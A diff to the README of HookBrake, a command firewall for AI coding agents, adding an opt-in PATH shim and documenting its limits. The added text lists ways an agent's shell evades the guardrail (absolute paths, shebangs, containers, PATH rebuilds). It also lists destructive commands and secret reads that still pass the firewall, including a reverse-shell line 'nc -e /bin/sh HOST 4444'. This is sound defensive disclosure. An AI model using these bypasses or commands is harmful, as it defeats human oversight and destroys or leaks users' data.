@@ -96,6 +96,38 @@ A sandbox is a stronger wall than a hook, and the two stack. HookBrake covers wh
 
 ---
 
+## Involuntary mode: a shim on PATH (opt-in, off by default)
+
+A hook only sees the tool calls a host routes to it. Where a host has no shell hook, the model can start a shell nothing
+of ours is in the path of. Involuntary mode puts a small shim first on PATH for one host session, so a shell the agent
+spawns **by name** - `bash -c ...`, `sh -c ...`, `zsh -c ...`, and on Windows `powershell`, `pwsh`, `cmd` - resolves
+through the same firewall, loop breaker, redactor and compactor `hookbrake wrap` uses.
+
+```bash
+hookbrake features enable shim
+hookbrake shim run -- claude     # this host, and every shell it spawns, for this session only
+hookbrake shim check             # run inside that session: is the shim first on PATH, and does it block?
+hookbrake features disable shim  # off again; nothing else changed
+```
+
+The launcher edits its own environment and execs; nothing on disk is changed, so a crash cannot leave a broken PATH
+behind and your own terminal is untouched. The firewall runs on every `-c` invocation whatever the environment says:
+an agent that exports a marker, or unsets one, or writes a fake record, is still checked.
+
+`hookbrake shim check` is the honest half. It reports **SHIM GUARDED** only when this run's own probe command resolved
+into this run's shim directory, the shim recorded handling it, the firewall refused it, and the throwaway git remote did
+not move. Anything else is **SHIM NOT PROVEN** or **SHIM NOT GUARDING**, with the reason printed.
+
+What it does not cover - this is the list, not a footnote: an **absolute path** (`/bin/bash -c ...`); a script with a
+`#!/bin/bash` **shebang**, which the kernel runs directly; a host that rebuilds PATH before it starts (an IDE, a desktop
+launch, `env -i`, cron, sudo's secure_path); a **container** or another machine (`docker exec`, **ssh**, a devcontainer,
+a CI runner, `wsl.exe`); a program that execs an interpreter itself (`python -c "os.system(...)"`,
+`subprocess.run(["/bin/sh", ...])`, node's `child_process`, `make`, npm scripts); and anything that is not a shell at
+all. On Windows, Microsoft's documented `CreateProcess` search order puts the system directory
+(`C:\Windows\System32`) and the current directory ahead of PATH, so a host that spawns `cmd` or `powershell` by name cannot be reached by a PATH shim: there this
+mode covers Git Bash, and a bare `powershell`/`pwsh`/`cmd` typed inside an existing PowerShell session, and no more. It
+is a second place for the same rules to run, not a sandbox.
+
 ## The four failure modes, in detail
 
 Autonomous coding agents (**Claude Code**, **OpenAI Codex CLI**, **Gemini CLI**, **Cursor**) regularly hit four failure modes at the tool-execution boundary:
@@ -299,6 +331,8 @@ hookbrake mcp                     # advisory MCP server over stdio: check a comm
 hookbrake audit [path] [--agent all|claude|codex|gemini] [--json]
 hookbrake ceiling <transcript.jsonl>   # Replay a session log: the most output compression could have saved there
 hookbrake wrap -- <command> [args...]   # Guard any CLI/agent command without native hooks
+hookbrake shim run -- <command>     # Involuntary mode: shim the shells a host spawns (opt-in)
+hookbrake shim check                # Prove the shim is first on PATH for a spawned shell, and that it blocks
 hookbrake compact <file|-> [--threshold 2500] [--save-artifacts] [--json]
 hookbrake retrieve <handle> [--out FILE] [--json]
 hookbrake ledger [--days 7] [--price-per-mtok 3.0] [--json]
@@ -481,6 +515,7 @@ Three named limits, in plain words, and nothing here is softened to make the res
 ## Limits
 
 * HookBrake is a guardrail, not a sandbox. A hook only sees tool calls the agent routes through it. Real containment needs the tool's own sandbox, a container or a restricted account.
+* Involuntary mode (`hookbrake shim run`) narrows the first half of that gap and does not close it: it covers a shell spawned by name, and the bypass list above says what it misses - an absolute interpreter path, a shebang, a container or another machine, a host that rebuilds PATH, and any program that execs its own interpreter.
 * The firewall and redactor are pattern rules. Commands built through command substitution, `eval`, encoding or other tools (for example `find -delete`) can get past them.
 * Threat model of the firewall: it catches common accidents by an agent that is trying to follow instructions, not a determined bypass. Checked against this version with the default config, these were still allowed: `python3 -c "import shutil; shutil.rmtree('/home')"` (deleting from another language), `rsync -a --delete /empty/ /home/`, `find ~ -delete`, `shred -u .env`, `tar czf x.tgz .env` and `truncate -s 0 .env` (other tools touching `.env`), `Select-String -Path .env -Pattern KEY`, `sls KEY .env` and `findstr KEY .env` (PowerShell/Windows-native reads of `.env` that the read rules miss), `git push --mirror origin`, `git clean -fdx`, `gh api -X DELETE repos/OWNER/REPO/git/refs/heads/main`, `git push origin ":$BRANCH"` (ref built at run time), and `nc -e /bin/sh HOST 4444`. Direct forms such as `rm -rf /`, `sudo rm -rf /`, `rm -fr /`, `git push --force origin main`, `git -C repo push --force origin main`, `git push origin :main` and `git push --delete origin master` (deleting the remote main or master branch, also with `:refs/heads/...` or `-d`), and `cat .env` or `cp .env x` were denied. Known gaps in the main/master push rules, verified in this version: `git push --force-with-lease origin main` is allowed (the lease form is treated as safe on purpose, but it can still overwrite main), and force written as a refspec is allowed when the branch is not the bare name (`git push origin +HEAD:main`, `git push origin +refs/heads/main:refs/heads/main`); `git push origin +main` is denied. The rules also overblock: they match command text, so `echo 'git push --force origin main'` and `git commit -m '... git push --force origin main ...'` are denied, and so is `git push --force --dry-run origin main` or `-n`, which would not push anything. This list is a sample from one probe session on 2026-11-28, not a complete list of what gets through.
 * Some routine but risky commands are warned about and then run by default, for example `git reset --hard`, `git clean -fd`, `terraform destroy` and `printenv`; the opt-in `strict_policy` setting denies them (see Modes). `rm -rf` on top-level system directories such as `/usr` or `/etc` is denied by default.
